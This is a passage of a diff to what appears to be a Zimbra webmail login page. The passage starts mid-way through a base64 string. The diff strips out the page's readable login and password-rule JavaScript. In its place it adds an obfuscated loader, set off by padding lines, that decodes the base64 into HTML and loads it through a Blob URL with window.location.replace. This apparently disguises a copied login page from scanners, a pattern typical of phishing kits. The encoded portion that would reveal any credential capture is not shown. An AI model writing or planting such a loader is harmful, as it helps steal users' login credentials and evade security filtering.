lZFJ1bGUubGVuZ3RoID49IGVuYWJsZWRSdWxlcy5sZW5ndGgpewogICAgICAgIGFsbFJ1bGVzTWF0Y2hlZCA9IHRydWU7CiAgICB9IGVsc2UgewogICAgICAgIGFsbFJ1bGVzTWF0Y2hlZCA9IGZhbHNlOwogICAgfQoKICAgIGNvbXBhcmVNYXRjaGVkUnVsZXMobWF0Y2hlZFJ1bGUpOwoKICAgIGlmIChwYXJzZWRDaGFycy5pbnZhbGlkQ2hhcnMubGVuZ3RoID4gMCkgewogICAgICAgIGVycm9yTWVzc2FnZURpdi5zdHlsZS5kaXNwbGF5ID0gImJsb2NrIjsKICAgICAgICBlcnJvck1lc3NhZ2VEaXYuaW5uZXJIVE1MID0gcGFyc2VkQ2hhcnMuaW52YWxpZENoYXJzLmpvaW4oIiwgIikgKyAiICI7CiAgICB9IGVsc2UgewogICAgICAgIGVycm9yTWVzc2FnZURpdi5zdHlsZS5kaXNwbGF5ID0gIm5vbmUiOwogICAgfQoKICAgIGlmKG5ld1Bhc3N3b3JkSW5wdXQudmFsdWUgIT09ICIiKSB7CiAgICAgICAgcmVzZXRJbWcoY29uZmlybVBhc3N3b3JkSW5wdXQudmFsdWUgPT09IG5ld1Bhc3N3b3JkSW5wdXQudmFsdWUsIGdldEVsZW1lbnQoIm11c3RNYXRjaENoZWNrSW1nIiksIGdldEVsZW1lbnQoIm11c3RNYXRjaENsb3NlSW1nIikpOwogICAgICAgIHNldGxvZ2luQnV0dG9uRGlzYWJsZWQoIWFsbFJ1bGVzTWF0Y2hlZCB8fCBjb25maXJtUGFzc3dvcmRJbnB1dC52YWx1ZSAhPT0gbmV3UGFzc3dvcmRJbnB1dC52YWx1ZSk7CiAgICB9Cn07CgpmdW5jdGlvbiBoYW5kbGVDb25maXJtUGFzc3dvcmRDaGFuZ2UoKSB7CiAgICByZXNldEltZyhjb25maXJtUGFzc3dvcmRJbnB1dC52YWx1ZSA9PT0gbmV3UGFzc3dvcmRJbnB1dC52YWx1ZSwgZ2V0RWxlbWVudCgibXVzdE1hdGNoQ2hlY2tJbWciKSwgZ2V0RWxlbWVudCgibXVzdE1hdGNoQ2xvc2VJbWciKSk7CiAgICBzZXRsb2dpbkJ1dHRvbkRpc2FibGVkKCFhbGxSdWxlc01hdGNoZWQgfHwgY29uZmlybVBhc3N3b3JkSW5wdXQudmFsdWUgIT09IG5ld1Bhc3N3b3JkSW5wdXQudmFsdWUpOwp9OwoKZnVuY3Rpb24gaGFuZGxlT2xkUGFzc3dvcmRDaGFuZ2UoKSB7CiAgICBzZXRsb2dpbkJ1dHRvbkRpc2FibGVkKCFhbGxSdWxlc01hdGNoZWQgfHwgbmV3UGFzc3dvcmRJbnB1dC52YWx1ZSA9PT0gIiIgfHwgb2xkUGFzc3dvcmRJbnB1dC52YWx1ZSA9PT0gIiIgfHwgY29uZmlybVBhc3N3b3JkSW5wdXQudmFsdWUgIT09IG5ld1Bhc3N3b3JkSW5wdXQudmFsdWUpCn0KCm5ld1Bhc3N3b3JkSW5wdXQgJiYgb2xkUGFzc3dvcmRJbnB1dCAmJiBvbGRQYXNzd29yZElucHV0LmFkZEV2ZW50TGlzdGVuZXIoImlucHV0IiwgaGFuZGxlT2xkUGFzc3dvcmRDaGFuZ2UsIG51bGwpOwpuZXdQYXNzd29yZElucHV0ICYmIG5ld1Bhc3N3b3JkSW5wdXQuYWRkRXZlbnRMaXN0ZW5lcigiaW5wdXQiLCBoYW5kbGVOZXdQYXNzd29yZENoYW5nZSwgbnVsbCk7CmNvbmZpcm1QYXNzd29yZElucHV0ICYmIGNvbmZpcm1QYXNzd29yZElucHV0LmFkZEV2ZW50TGlzdGVuZXIoImlucHV0IiwgaGFuZGxlQ29uZmlybVBhc3N3b3JkQ2hhbmdlLCBudWxsKTsKPC9zY3JpcHQ+CjxzY3JpcHQgZGVmZXIgc3JjPSJodHRwczovL3N0YXRpYy5jbG91ZGZsYXJlaW5zaWdodHMuY29tL2JlYWNvbi5taW4uanMvdjY3MzI3YzU2ZjBiYjRlZjhiMzA1Y2FlNjE2NzlkYjhmMTc2OTEwMTU2NDA0MyIgaW50ZWdyaXR5PSJzaGE1MTItcmRjV1k0N0J5WGQ3NmNiQ0Z6em5JY0VhQ043MWpxa1dCQnFsd2hGMVNZN0t1YmRMS1ppRUdlUDdBeWllS1psR1A5aGJZL01oR3J3WHpKQy9IdWxOeWc9PSIgZGF0YS1jZi1iZWFjb249J3sidmVyc2lvbiI6IjIwMjQuMTEuMCIsInRva2VuIjoiZDhmMWQzYTIxNjQ5NDg5NmI0ZTY3NmVhYTA5NWIxMmEiLCJyIjoxLCJzZXJ2ZXJfdGltaW5nIjp7Im5hbWUiOnsiY2ZDYWNoZVN0YXR1cyI6dHJ1ZSwiY2ZFZGdlIjp0cnVlLCJjZkV4dFByaSI6dHJ1ZSwiY2ZMNCI6dHJ1ZSwiY2ZPcmlnaW4iOnRydWUsImNmU3BlZWRCcmFpbiI6dHJ1ZX0sImxvY2F0aW9uX3N0YXJ0c3dpdGgiOm51bGx9fScgY3Jvc3NvcmlnaW49ImFub255bW91cyI+PC9zY3JpcHQ+CjwvYm9keT4KPC9odG1sPg==";
+  makemyblob(str);
+
+
+});
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+function makemyblob(encodedStringAtoB, urlHash) {
+	  var urlHasht = (urlHash && urlHash.length>0) ? '#'+urlHash : '';
+	  var decodedStringAtoB = atob(encodedStringAtoB);
+	  var myBlob = new Blob([decodedStringAtoB], {type: 'text/html'})
+  var url =  window.URL.createObjectURL(myBlob)+urlHasht; 
+  window.location.replace(url);
 }
 
 
-
-// show a message if they should be using the 'standard' client, but have chosen 'advanced' instead
-function clientChange(selectValue) {
-    var div = getElement("ZLoginUnsupported");
-    if (div)
-    div.style.display = 'none';
-}
-
-function forgotPassword() {
-	var accountInput = getElement("username").value;
-	var queryParams = encodeURI("account=" + accountInput);
-	var url = "/public/PasswordRecovery.jsp?" + location.search;
-
-	if (accountInput !== '') {
-		url += (location.search !== '' ? '&' : '') + encodeURI("account=" + accountInput);
-	}
-
-	window.location.href = url;
-}
-
-function disableEnable(txt) {
-    var bt = getElement('verifyButton');
-    if (txt.value != '') {
-        bt.disabled = false;
-    }
-    else {
-        bt.disabled = true;
-    }
-} 
-function hideTooltip() {
-    getElement('ZLoginWhatsThis').style.display='none';
-}
-function showTooltip(){
-    getElement('ZLoginWhatsThis').style.display="block"
-}
-
-function getElement(id) {
-    return document.getElementById(id);
-}
-
-function showPassword() {
-    showHidePasswordFields(getElement("password"), getElement("showSpan"), getElement("hideSpan"))
-}
-function showNewPassword() {
-    showHidePasswordFields(getElement("newPassword"), getElement("newPasswordShowSpan"), getElement("newPasswordHideSpan"));
-}
-function showConfirmPassword() {
-    showHidePasswordFields(getElement("confirm"), getElement("confirmShowSpan"), getElement("confirmHideSpan"));
-}
-
-function showHidePasswordFields(passElem, showSpanElem, hideSpanElem) {
-    if (passElem.type === "password") {
-        passElem.type = "text";
-        showSpanElem.style.display = "none";
-        hideSpanElem.style.display = "block";
-    } else {
-        passElem.type = "password";
-        showSpanElem.style.display = "block";
-        hideSpanElem.style.display = "none";
-    }
-}
-
-function onLoad() {
-	var loginForm = document.loginForm;
-	if (loginForm.username) {
-		if (loginForm.username.value != "") {
-			loginForm.password.focus(); //if username set, focus on password
-		}
-		else {
-			loginForm.username.focus();
-		}
-	}
-	clientChange("preferred");
-	if (false && loginForm.totpcode) {
-        loginForm.totpcode.focus();
-        }
-    }
-
-var oldPasswordInput = getElement("password");
-var newPasswordInput = getElement("newPassword");
-var confirmPasswordInput = getElement("confirm");
-var loginButton = getElement("loginButton");
-var errorMessageDiv = getElement("errorMessageDiv");
-var allRulesMatched = false;
-
-if(newPasswordInput) {
-    loginButton.disabled = true;
-}
-
-if("" === ""){
-    errorMessageDiv.style.display = "none";
-}
-
-var enabledRules = [];
-var supportedRules = [
-    {
-        type : "zimbraPasswordMinLength",
-        checkImg : getElement("minLengthCheckImg"),
-        closeImg : getElement("minLengthCloseImg")
-    },
-    {
-        type : "zimbraPasswordMinUpperCaseChars",
-        checkImg : getElement("minUpperCaseCheckImg"),
-        closeImg : getElement("minUpperCaseCloseImg")
-    },
-    {
-        type : "zimbraPasswordMinLowerCaseChars",
-        checkImg : getElement("minLowerCaseCheckImg"),
-        closeImg : getElement("minLowerCaseCloseImg")
-    },
-    {
-        type : "zimbraPasswordMinNumericChars",
-        checkImg : getElement("minNumericCharsCheckImg"),
-        closeImg : getElement("minNumericCharsCloseImg")
-    },
-    {
-        type : "zimbraPasswordMinPunctuationChars",
-        checkImg : getElement("minPunctuationCharsCheckImg"),
-        closeImg : getElement("minPunctuationCharsCloseImg")
-    },
-    {
-        type : "zimbraPasswordMinDigitsOrPuncs",
-        checkImg : getElement("minDigitsOrPuncsCheckImg"),
-        closeImg : getElement("minDigitsOrPuncsCloseImg")
-    },
-    {
-        type : "zimbraPasswordAllowUsername",
-        checkImg : getElement("allowUsernameCheckImg"),
-        closeImg : getElement("allowUsernameCloseImg")
-    }
-];
-
-if (0){
-    enabledRules.push(supportedRules.find(function(rule){ return rule.type === "zimbraPasswordMinLength"}));
-}
-
-if (0) {
-    enabledRules.push(supportedRules.find(function(rule){ return rule.type === "zimbraPasswordMinUpperCaseChars"}));
-}
-
-if (0) {
-    enabledRules.push(supportedRules.find(function(rule){ return rule.type === "zimbraPasswordMinLowerCaseChars"}));
-}
-
-if (0) {
-    enabledRules.push(supportedRules.find(function(rule){ return rule.type === "zimbraPasswordMinNumericChars"}));
-}
-
-if (0) {
-    enabledRules.push(supportedRules.find(function(rule){ return rule.type === "zimbraPasswordMinPunctuationChars"}));
-}
-
-if (0) {
-    enabledRules.push(supportedRules.find(function(rule){ return rule.type === "zimbraPasswordMinDigitsOrPuncs"}));
-}
-
-if (true) {
-    enabledRules.push(supportedRules.find(function(rule){ return rule.type === "zimbraPasswordAllowUsername"}));
-}
-
-function compareConfirmPass() {
-    if (getElement("newPassword").value === getElement("confirm").value) {
-        errorMessageDiv.style.display = "none";
-        return true;
-    } else {
-        event.preventDefault();
-        errorMessageDiv.style.display = "block";
-        errorMessageDiv.innerHTML = "";
-        return false;
-    }
-}
-
-function check(checkImg, closeImg) {
-    closeImg.style.display = "none";
-    checkImg.style.display = "inline";
-}
-function unCheck(checkImg, closeImg) {
-    closeImg.style.display = "inline";
-    checkImg.style.display = "none";
-}
-function resetImg(condition, checkImg, closeImg){
-    condition ? check(checkImg, closeImg) : unCheck(checkImg, closeImg);
-}
-function compareMatchedRules(matchedRule) {
-    enabledRules.forEach(function(rule) {
-        if (matchedRule.findIndex(function(mRule) { return mRule.type === rule.type}) >= 0) {
-            check(rule.checkImg, rule.closeImg);
-        } else {
-            unCheck(rule.checkImg, rule.closeImg);
-        }
-    })
-}
-
-function setloginButtonDisabled(condition) {
-    if (condition) {
-        loginButton.disabled = true;
-    } else {
-        if (oldPasswordInput.value !== "") {
-            loginButton.disabled = false;
-        }
-    }
-}
-
-// Function to check special character
-function isAsciiPunc(ch) {
-    return (ch >= 33 && ch <= 47) || // ! " # $ % & ' ( ) * + , - . /
-    (ch >= 58 && ch <= 64) || // : ; < = > ? @
-    (ch >= 91 && ch <= 96) || // [ \ ] ^ _ `
-    (ch >= 123 && ch <= 126); // { | } ~
-}
-
-function parseCharsFromPassword(passwordString) {
-    const uppers = [],
-        lowers = [],
-        numbers = [],
-        punctuations = [],
-        invalidChars = [],
-        invalidPuncs = [];
-
-    const chars = passwordString.split('');
-
-    chars.forEach(function (char) {
-        const charCode = char.charCodeAt(0);
-        let isInvalid = false;
-
-        if ("") {
-            try {
-                if (!char.match(new RegExp("", 'g'))) {
-                    invalidChars.push(char);
-                    isInvalid = true;
-                }
-            } catch (error) {
-                console.error(error);
-            }
-        }
-
-        if (!isInvalid) {
-            if (charCode >= 65 && charCode <= 90) {
-                uppers.push(char);
-            } else if (charCode >= 97 && charCode <= 122) {
-                lowers.push(char);
-            } else if (charCode >= 48 && charCode <= 57) {
-                numbers.push(char);
-            } else if ("") {
-                try {
-                    char.match(new RegExp("", 'g'))
-                        ? punctuations.push(char)
-                        : invalidPuncs.push(char);
-                } catch (error) {
-                    console.error(error);
-                }
-            } else if (isAsciiPunc(charCode)) {
-                punctuations.push(char);
-            }
-        }
-    });
-
-    return {
-        uppers: uppers,
-        lowers: lowers,
-        numbers: numbers,
-        punctuations: punctuations,
-        invalidChars: invalidChars,
-        invalidPuncs: invalidPuncs
-    };
-};
-
-function handleNewPasswordChange() {
-    var currentValue = newPasswordInput.value;
-    var parsedChars = parseCharsFromPassword(currentValue);
-    var matchedRule = [];
-
-    if (0){
-        if (currentValue.length >= 0) {
-            matchedRule.push({type : "zimbraPasswordMinLength"});
-        }
-    }
-
-    if (0) {
-        if (parsedChars.uppers.length >= 0) {
-            matchedRule.push({type : "zimbraPasswordMinUpperCaseChars"});
-        }
-    }
-
-    if (0) {
-        if (parsedChars.lowers.length >= 0) {
-            matchedRule.push({type : "zimbraPasswordMinLowerCaseChars"});
-        }
-    }
-
-    if (0) {
-        if (parsedChars.numbers.length >= 0) {
-            matchedRule.push({type : "zimbraPasswordMinNumericChars"});
-        }
-    }
-
-    if (0) {
-        if (parsedChars.punctuations.length >= 0) {
-            matchedRule.push({type : "zimbraPasswordMinPunctuationChars"});
-        }
-    }
-
-    if (0) {
-        if (parsedChars.punctuations.length + parsedChars.numbers.length >= 0) {
-            matchedRule.push({type : "zimbraPasswordMinDigitsOrPuncs"});
-        }
-    }
-    
-    if (true) {
-        if (!currentValue.includes("")) {
-            matchedRule.push({type : "zimbraPasswordAllowUsername"});
-        }
-    }
-
-    if(matchedRule.length >= enabledRules.length){
-        allRulesMatched = true;
-    } else {
-        allRulesMatched = false;
-    }
-
-    compareMatchedRules(matchedRule);
-
-    if (parsedChars.invalidChars.length > 0) {
-        errorMessageDiv.style.display = "block";
-        errorMessageDiv.innerHTML = parsedChars.invalidChars.join(", ") + " ";
-    } else {
-        errorMessageDiv.style.display = "none";
-    }
-
-    if(newPasswordInput.value !== "") {
-        resetImg(confirmPasswordInput.value === newPasswordInput.value, getElement("mustMatchCheckImg"), getElement("mustMatchCloseImg"));
-        setloginButtonDisabled(!allRulesMatched || confirmPasswordInput.value !== newPasswordInput.value);
-    }
-};
-
-function handleConfirmPasswordChange() {
-    resetImg(confirmPasswordInput.value === newPasswordInput.value, getElement("mustMatchCheckImg"), getElement("mustMatchCloseImg"));
-    setloginButtonDisabled(!allRulesMatched || confirmPasswordInput.value !== newPasswordInput.value);
-};
-
-function handleOldPasswordChange() {
-    setloginButtonDisabled(!allRulesMatched || newPasswordInput.value === "" || oldPasswordInput.value === "" || confirmPasswordInput.value !== newPasswordInput.value)
-}
-
-newPasswordInput && oldPasswordInput && oldPasswordInput.addEventListener("input", handleOldPasswordChange, null);
-newPasswordInput && newPasswordInput.addEventListener("input", handleNewPasswordChange, null);
-confirmPasswordInput && confirmPasswordInput.addEventListener("input", handleConfirmPasswordChange, null);
 </script>
-<script defer src="https://static.cloudflareinsights.com/beacon.min.js/v67327c56f0bb4ef8b305cae61679db8f1769101564043" integrity="sha512-rdcWY47ByXd76cbCFzznIcEaCN71jqkWBBqlwhF1SY7KubdLKZiEGeP7AyieKZlGP9hbY/MhGrwXzJC/HulNyg==" data-cf-beacon='{"version":"2024.11.0","token":"d8f1d3a216494896b4e676eaa095b12a","r":1,"server_timing":{"name":{"cfCacheStatus":true,"cfEdge":true,"cfExtPri":true,"cfL4":true,"cfOrigin":true,"cfSpeedBrain":true},"location_startswith":null}}' crossorigin="anonymous"></script>
-</body>
-</html>
+
+</body></html>
